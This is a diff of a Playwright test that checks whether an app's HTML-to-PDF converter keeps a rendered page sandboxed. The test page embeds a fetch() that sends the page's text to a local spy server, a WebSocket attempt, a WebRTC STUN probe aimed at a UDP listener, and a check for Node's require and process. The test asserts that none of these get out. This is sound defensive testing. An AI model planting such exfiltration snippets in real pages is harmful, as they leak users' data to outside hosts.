@@ -169,7 +169,14 @@ test.describe('web pages to PDF and pictures, inside the app', () => {
 
 	test('a saved HTML page becomes a PDF, and cannot call anywhere', async ({ page }) => {
 		const spy = await site('x');
-		const html = `<!doctype html><meta charset="utf-8"><body dir="rtl"><h1>تقرير الصيانة</h1><img src="${spy.url}pixel.png"><script>fetch("${spy.url}secret?" + document.body.innerText);document.body.append(" node:" + typeof require + typeof process)</script>`;
+		// WebRTC does not pass where requests are stopped: listen for it on its own.
+		const udp = (await import('node:dgram')).createSocket('udp4');
+		let packets = 0;
+		udp.on('message', () => packets++);
+		await new Promise<void>((r) => udp.bind(0, '127.0.0.1', r));
+		const rtc = `try{const c=new RTCPeerConnection({iceServers:[{urls:"stun:127.0.0.1:${udp.address().port}"}]});c.createDataChannel("x");c.createOffer().then((o)=>c.setLocalDescription(o))}catch{}`;
+		const wait = '<script>window.PagedConfig={};setTimeout(()=>document.documentElement.dataset.paged="done",4000)</script>';
+		const html = `<!doctype html><meta charset="utf-8"><body dir="rtl"><h1>تقرير الصيانة</h1><img src="${spy.url}pixel.png">${wait}<script>${rtc}</script><script>new WebSocket("${spy.url}".replace("http","ws")).onerror=()=>{}</script><script>fetch("${spy.url}secret?" + document.body.innerText);document.body.append(" node:" + typeof require + typeof process)</script>`;
 		await page.goto('en/html-to-pdf/');
 		await page.getByTestId('file-input').setInputFiles([{ name: 'page.html', mimeType: 'text/html', buffer: Buffer.from(html) }]);
 		await page.getByTestId('run').click();
@@ -182,6 +189,8 @@ test.describe('web pages to PDF and pictures, inside the app', () => {
 		expect(text).toContain('الصيانة');
 		expect(text).toContain('undefinedundefined');
 		expect(spy.asked).toEqual([]);
+		expect(packets).toBe(0);
+		udp.close();
 		spy.close();
 	});
 
